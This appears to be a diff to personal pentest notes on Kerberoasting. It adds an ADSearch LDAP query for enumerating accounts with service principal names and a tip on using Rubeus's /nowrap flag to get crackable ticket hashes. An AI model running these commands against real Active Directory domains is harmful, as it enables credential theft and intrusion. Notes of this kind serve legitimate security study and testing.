@@ -32,6 +32,14 @@ A lot of notes taken from https://room362.com/post/2016/kerberoast-pt1/ series o
 
 Also https://pentestlab.blog/2018/06/12/kerberoast/
 
+## Find users with SPN before roasting
+
+Can be stealthier as you just roast account you want to roast. 
+
+```
+ADSearch.exe --search "(&(objectCategory=user)(servicePrincipalName=*))" --attributes cn,servicePrincipalName,samAccountName
+```
+
 ## Retrieving SPN Tickets
 
 ### SetSPN
@@ -171,6 +179,9 @@ Kerberoast a specific user:
 Kerberoasting a specific SPN:
 
 `rubeus.exe kerberoast /spn:blah/domain`
+
+The `/nowrap` is useful for cracking as the hash is on one line.
+
 
 ## Requesting SPN Kerberos Tickets
 
